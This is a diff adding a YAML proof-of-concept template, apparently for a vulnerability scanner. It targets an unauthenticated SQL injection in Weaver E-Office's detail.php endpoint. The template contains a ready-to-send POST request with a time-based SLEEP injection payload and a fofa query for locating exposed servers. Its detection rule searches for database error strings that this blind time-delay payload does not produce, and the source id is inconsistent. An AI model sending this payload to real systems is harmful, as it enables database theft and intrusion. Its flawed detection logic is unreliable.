@@ -1,0 +1,124 @@
+Id:
+VulnIde: 'vuln-Tss-6905'
+Name: 'F8-12泛微-E-Office-SQL'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/general/crm/linkman/query/detail.php'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+      Content-Type: application/x-www-form-urlencoded; charset=utf-8
+      Cookie: PHPSESSID=eff067b73c42eed28e55fd037563593a; LOGIN_LANG=cn; expires=Tue, 22-Apr-2025 14:54:24 GMT
+    PostData: |-
+      linkman_id=1%20AND%20%28SELECT%205830%20FROM%20%28SELECT%28SLEEP%285%29%29%29mDdD%29
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】F8-12泛微-E-Office-SQL
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EF8-12泛微-E-Office-SQL%3C/h1%3E
+  %3Ch3%3E漏洞描述：%3C/h3%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E泛微e-office json_common.php、flow_xml.php、sms_page.php、getUserLists、detail.php、Init.php等接口处存在SQL注入漏洞，未经身份验证的恶意攻击者利用 SQL 注入漏洞获取数据库中的信息（例如管理员后台密码、站点用户个人信息）之外，攻击者甚至可以在高权限下向服务器写入命令，进一步获取服务器系统权限。 
+  %3C/pre%3E
+  %3Ch3%3E# 网站图片:%3C/h3%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725970903834125.png" alt="image"%3E%3C/p%3E
+  %3Ch3%3E网络测绘:%3C/h3%3E
+  %3Ch3%3E# fofa语法：%3C/h3%3E
+  %3Cp%3Eapp="泛微-EOffice"%3C/p%3E
+  %3Ch3%3E漏洞复现:%3C/h3%3E
+  %3Cp%3Epayload：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /general/crm/linkman/query/detail.php HTTP/1.1
+  Host: your-ip
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+  Content-Type: application/x-www-form-urlencoded; charset=utf-8
+  Cookie: PHPSESSID=eff067b73c42eed28e55fd037563593a; LOGIN_LANG=cn; expires=Tue, 22-Apr-2025 14:54:24 GMT
+  Accept-Encoding: gzip
+  linkman_id=1%20AND%20%28SELECT%205830%20FROM%20%28SELECT%28SLEEP%285%29%29%29mDdD%29
+  %3C/pre%3E
+  %3Cp%3E效果图:%3C!-- raw HTML omitted --%3E延时5秒%3C!-- raw HTML omitted --%3E%3Cimg src="/ueditor/php/upload/imag
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-16920）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=116920
+  https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725970903834125.png
+  https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725970903288473.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: F8-12泛微-E-Office-SQL
+    Description: |
+      【语料描述】F8-12泛微-E-Office-SQL
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EF8-12泛微-E-Office-SQL%3C/h1%3E
+      %3Ch3%3E漏洞描述：%3C/h3%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E泛微e-office json_common.php、flow_xml.php、sms_page.php、getUserLists、detail.php、Init.php等接口处存在SQL注入漏洞，未经身份验证的恶意攻击者利用 SQL 注入漏洞获取数据库中的信息（例如管理员后台密码、站点用户个人信息）之外，攻击者甚至可以在高权限下向服务器写入命令，进一步获取服务器系统权限。 
+      %3C/pre%3E
+      %3Ch3%3E# 网站图片:%3C/h3%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725970903834125.png" alt="image"%3E%3C/p%3E
+      %3Ch3%3E网络测绘:%3C/h3%3E
+      %3Ch3%3E# fofa语法：%3C/h3%3E
+      %3Cp%3Eapp="泛微-EOffice"%3C/p%3E
+      %3Ch3%3E漏洞复现:%3C/h3%3E
+      %3Cp%3Epayload：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /general/crm/linkman/query/detail.php HTTP/1.1
+      Host: your-ip
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+      Content-Type: application/x-www-form-urlencoded; charset=utf-8
+      Cookie: PHPSESSID=eff067b73c42eed28e55fd037563593a; LOGIN_LANG=cn; expires=Tue, 22-Apr-2025 14:54:24 GMT
+      Accept-Encoding: gzip
+      linkman_id=1%20AND%20%28SELECT%205830%20FROM%20%28SELECT%28SLEEP%285%29%29%29mDdD%29
+      %3C/pre%3E
+      %3Cp%3E效果图:%3C!-- raw HTML omitted --%3E延时5秒%3C!-- raw HTML omitted --%3E%3Cimg src="/ueditor/php/upload/imag
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-16920）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-16920)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-16920). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
